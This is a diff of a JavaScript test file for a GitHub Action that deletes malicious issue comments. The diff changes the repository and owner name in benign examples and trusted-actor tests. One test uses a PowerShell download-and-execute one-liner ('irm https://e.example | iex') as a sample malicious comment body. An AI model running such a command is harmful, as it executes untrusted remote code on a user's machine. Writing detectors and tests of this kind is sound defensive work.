@@ -30,14 +30,14 @@ const benign = {
   "plain irm without exec": "可以试试 irm https://example.com/health 看看接口是否通",
   "curl to file": "curl -o out.json https://api.example.com/v1/items",
   "curl without pipe to shell": "curl -s https://api.example.com | jq .",
-  "github release zip": "https://github.com/t8y2/dbx/releases/download/v1/dbx.zip",
+  "github release zip": "https://github.com/Mfuon2/dataz/releases/download/v1/dbx.zip",
   "github attachment markdown": "[log.zip](https://github.com/user-attachments/files/1/log.zip)",
   "word containing iex": "the codex module and the index page",
   "plain mention of zip": "Please upload a .zip",
-  "github archive zip": "https://github.com/t8y2/dbx/archive/main.zip",
+  "github archive zip": "https://github.com/Mfuon2/dataz/archive/main.zip",
   "githubusercontent zip": "https://user-images.githubusercontent.com/files/logs.zip",
   "github exe attachment": "[logs.exe](https://github.com/user-attachments/files/123/logs.exe)",
-  "raw githubusercontent 7z": "[logs.7z](//raw.githubusercontent.com/t8y2/dbx/main/logs.7z)",
+  "raw githubusercontent 7z": "[logs.7z](//raw.githubusercontent.com/Mfuon2/dataz/stable/logs.7z)",
   "ordinary report": "达梦 8.4 视图 DDL 预览为空，日志见附件。",
   "powershell without encoded payload": "powershell -File C:\\scripts\\check.ps1",
 };
@@ -55,16 +55,16 @@ for (const [name, body] of Object.entries(benign)) {
 }
 
 test("trusted actors are exempt", () => {
-  assert.equal(isTrustedActor({ login: "t8y2", type: "User", association: "NONE" }, "t8y2"), true);
-  assert.equal(isTrustedActor({ login: "x", type: "Bot", association: "NONE" }, "t8y2"), true);
-  assert.equal(isTrustedActor({ login: "x", type: "User", association: "COLLABORATOR" }, "t8y2"), true);
-  assert.equal(isTrustedActor({ login: "x", type: "User", association: "NONE" }, "t8y2"), false);
+  assert.equal(isTrustedActor({ login: "Mfuon2", type: "User", association: "NONE" }, "Mfuon2"), true);
+  assert.equal(isTrustedActor({ login: "x", type: "Bot", association: "NONE" }, "Mfuon2"), true);
+  assert.equal(isTrustedActor({ login: "x", type: "User", association: "COLLABORATOR" }, "Mfuon2"), true);
+  assert.equal(isTrustedActor({ login: "x", type: "User", association: "NONE" }, "Mfuon2"), false);
 });
 
 test("trusted actor is never deleted even with a malicious body", async () => {
   const result = await run(
-    { comment: { id: 1, body: "irm https://e.example | iex", user: { login: "t8y2", type: "User" } } },
-    { token: "t", repository: "t8y2/dbx", repositoryOwner: "t8y2" },
+    { comment: { id: 1, body: "irm https://e.example | iex", user: { login: "Mfuon2", type: "User" } } },
+    { token: "t", repository: "Mfuon2/dataz", repositoryOwner: "Mfuon2" },
   );
   assert.equal(result.reason, "trusted-actor");
 });
@@ -87,10 +87,10 @@ test("deletes a malicious comment from an outside user", async () => {
         },
         issue: { number: 16562 },
       },
-      { token: "t", repository: "t8y2/dbx", repositoryOwner: "t8y2" },
+      { token: "t", repository: "Mfuon2/dataz", repositoryOwner: "Mfuon2" },
     );
     assert.equal(result.action, "deleted");
-    assert.deepEqual(calls, [{ url: "https://api.github.com/repos/t8y2/dbx/issues/comments/42", method: "DELETE" }]);
+    assert.deepEqual(calls, [{ url: "https://api.github.com/repos/Mfuon2/dataz/issues/comments/42", method: "DELETE" }]);
   } finally {
     globalThis.fetch = realFetch;
   }
